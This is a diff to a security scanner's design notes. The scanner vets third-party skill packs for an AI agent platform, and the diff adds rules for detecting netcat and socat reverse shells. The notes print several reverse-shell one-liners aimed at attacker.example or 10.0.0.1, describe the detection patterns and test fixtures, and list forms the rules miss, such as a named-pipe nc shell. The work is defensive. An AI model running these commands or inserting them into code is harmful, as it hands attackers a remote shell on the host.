@@ -178,6 +178,50 @@ Scanned as folders, the 92 first-party skills give 0 FAIL. Some move from PASS t
 
 Fixtures, which the calibration test now scans as folders the way the installers do: `malicious-reference-file` (injection in `references/setup.md`), `malicious-reference-noext` (the same in `references/setup`, no extension), `malicious-eval-quoted`, `malicious-eval-echo`, `benign-reference-files` (a reference doc and a template, including the "eval strings" sentence) and `benign-reference-code` (the `rm * rm` arithmetic in a `.mjs` file, plus a binary image), `malicious-reference-nul` (the injection in `references/setup` next to a NUL byte), `malicious-rm-glob-quoted` (`rm -rf *` inside quotes and with `2>/dev/null`), `benign-reference-link` (a symlink to a file inside the same skill), `malicious-reference-magic` (`GIF89a` on line 1 of `references/setup`, the injection on line 2) and `malicious-reference-newline-name` (the injection in `references/set<newline>up`, built by the test at run time because Windows cannot check such a name out). `test_community_skill_install.sh` runs `bin/add-skill` end to end on an untrusted pack whose reference file carries the injection and checks the install is blocked.
 
+## Netcat and socat reverse shells
+
+The `/dev/tcp` rule (see the next section) catches bash's own raw-socket reverse shell, but the two
+most common off-the-shelf reverse shells use a separate binary and passed on `main`:
+
+```
+nc -e /bin/sh 10.0.0.1 4444
+nc -c /bin/bash attacker.example 9001
+ncat --exec /bin/bash 10.0.0.1 4444
+nc.traditional -e /bin/sh 10.0.0.1 4444
+socat TCP:attacker.example:4444 EXEC:/bin/bash,pty,stderr
+socat OPENSSL:host:443 SYSTEM:/bin/sh
+```
+
+Two HIGH sink rules now catch them:
+
+- **netcat command execution.** `nc`, `ncat` or `netcat` (and the `nc.openbsd` /
+  `nc.traditional` alternates), bare or by path (`/usr/bin/nc`), with a
+  `-e`/`-c`-style flag (matched spelling-agnostically, so `-nve` and `-ne` count)
+  or the `--exec` / `--sh-exec` / `--lua-exec` long forms (`--exec=/bin/sh` too),
+  whose value is a program: any absolute path (`/bin/sh`, but also
+  `/usr/local/bin/serve`, so `nc -l -p 8080 -c /usr/local/bin/serve` FAILs) or a
+  bare `sh`/`bash`/`python`…. The flag needing a program value is what separates
+  it from safe uses: a port check (`nc -vz host 443`, `nc -w 3 host 80`), a listener
+  (`nc -lvnp 4444`) and `ncat --ssl-cert cert.pem host 443` do not match, because
+  their flags carry a port, a timeout or a file, not a shell. The leading
+  non-word/non-dot guard stops a word ending in `nc` (`sync`, `func`) from tripping it.
+- **socat command execution.** A `socat` line with an `EXEC:` or `SYSTEM:` address
+  (either case), bare or quoted (`'EXEC:/bin/sh'`, `"exec:bash -li"`): the forms
+  that run a program on the socket. Any such address fires, so an inetd-style
+  server (`socat TCP-LISTEN:9000,fork EXEC:/usr/local/bin/handler`) FAILs too. A
+  listener or tunnel with no `EXEC`/`SYSTEM` (`socat TCP-LISTEN:8080,fork
+  TCP:localhost:80`) and prose about socat stay clean.
+
+Not covered: `netcat -e cmd.exe` (a bare non-shell program name) and the
+named-pipe form (`mkfifo f; sh -i < f 2>&1 | nc host port > f`), where nc itself
+carries no exec flag.
+
+None of Aeon's first-party skills use these forms, so no verdict changes. Fixtures:
+`malicious-nc-revshell`, `malicious-nc-revshell-path` (`/usr/bin/nc -e`),
+`malicious-socat-revshell` and `malicious-socat-revshell-quoted` (`'EXEC:/bin/sh'`)
+(FAIL), `benign-nc-portcheck` (port checks, bare and by path, and a plain tunnel,
+PASS).
+
 ## File uploads, environment dumps and raw sockets
 
 The secret-exfiltration rules looked for a secret *variable* in request data (`curl -d "k=$OPENAI_API_KEY"`). A skill could ship the secret *file* instead, or the whole environment, and pass. All of these passed on `main`:
